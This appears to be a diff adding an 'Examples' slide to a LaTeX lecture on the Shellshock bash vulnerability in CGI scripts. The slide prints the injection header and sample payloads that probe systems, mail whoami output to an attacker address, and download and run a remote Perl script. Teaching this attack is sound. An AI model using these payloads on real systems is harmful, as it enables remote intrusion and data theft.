@@ -152,8 +152,50 @@ an attacker has remote command execution.
 CGI scripts are  used for dynamic websites. Generally, the data from an HTTP request is given to a script, and the script displays a response HTML to be sent back.
 \end{frame}
 
-\begin{frame}
+\begin{frame}[fragile]
 \frametitle{Examples}
+
+\begin{columns}
+\column{0.7\textwidth}
+\begin{minted}{bash}
+HTTP_USER_AGENT='() { :;}; #payload'
+\end{minted}
+\end{columns}
+
+\begin{onlyenv}<2-3>
+Payload: \\
+\end{onlyenv}
+
+\begin{onlyenv}<2>
+\begin{minted}{bash}
+/bin/bash -c "echo [random string]"; /bin/uname -a\x0a\x0a
+
+echo \x22Content-type: text/plain\x22; echo; uname -a;
+
+echo content-type:text/plain;echo;echo [random string]
+
+/bin/sleep 20 | /sbin/sleep 20 | /usr/bin/sleep 20
+
+ping -c 1 -p [random string] attacker-machine.com
+
+
+\end{minted}
+\end{onlyenv}
+\begin{onlyenv}<3>
+\begin{minted}{bash}
+/usr/bin/wget http://attacker-controlled.com/[random]
+	>> /dev/null
+
+/bin/bash -c \"whoami | 
+	mail -s 'targetsite.com' attacker@gmail.com\"
+
+/bin/bash -c \"cd /tmp;
+	wget http://213.x.x.x/ji;
+	curl -O /tmp/ji http://213.x.x.x/ji ;
+	perl /tmp/ji;rm -rf /tmp/ji\"
+
+\end{minted}
+\end{onlyenv}
 \end{frame}
 
 \section*{References}
